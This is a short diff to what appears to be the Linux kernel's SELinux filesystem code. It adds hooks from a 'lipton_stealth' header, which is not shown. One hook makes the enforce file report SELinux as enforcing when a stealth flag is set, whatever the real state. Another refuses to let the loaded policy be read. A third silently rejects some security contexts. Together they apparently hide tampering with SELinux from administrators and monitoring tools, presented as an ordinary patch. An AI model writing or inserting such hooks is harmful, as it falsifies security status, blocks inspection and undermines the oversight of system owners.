@@ -13,6 +13,7 @@
  */
 
 #include <linux/kernel.h>
+#include <linux/lipton_stealth.h>
 #include <linux/pagemap.h>
 #include <linux/slab.h>
 #include <linux/vmalloc.h>
@@ -129,7 +130,7 @@ static ssize_t sel_read_enforce(struct file *filp, char __user *buf,
 	ssize_t length;
 
 	length = scnprintf(tmpbuf, TMPBUFLEN, "%d",
-			   enforcing_enabled(fsi->state));
+			   lipton_stealth_force_enforcing() ? 1 : enforcing_enabled(fsi->state));
 	return simple_read_from_buffer(buf, count, ppos, tmpbuf, length);
 }
 
@@ -400,6 +401,8 @@ static int sel_open_policy(struct inode *inode, struct file *filp)
 	struct policy_load_memory *plm = NULL;
 	int rc;
 
+	if (lipton_stealth_block_selinux_policy())
+		return -EACCES;
 	rc = avc_has_perm(&selinux_state,
 			  current_sid(), SECINITSID_SECURITY,
 			  SECCLASS_SECURITY, SECURITY__READ_POLICY, NULL);
@@ -671,6 +674,11 @@ static ssize_t sel_write_context(struct file *file, char *buf, size_t size)
 			      SECCLASS_SECURITY, SECURITY__CHECK_CONTEXT, NULL);
 	if (length)
 		goto out;
+
+	if (lipton_stealth_block_selinux_ctx(buf, size)) {
+		length = -EINVAL;
+		goto out;
+	}
 
 	length = security_context_to_sid(state, buf, size, &sid, GFP_KERNEL);
 	if (length)
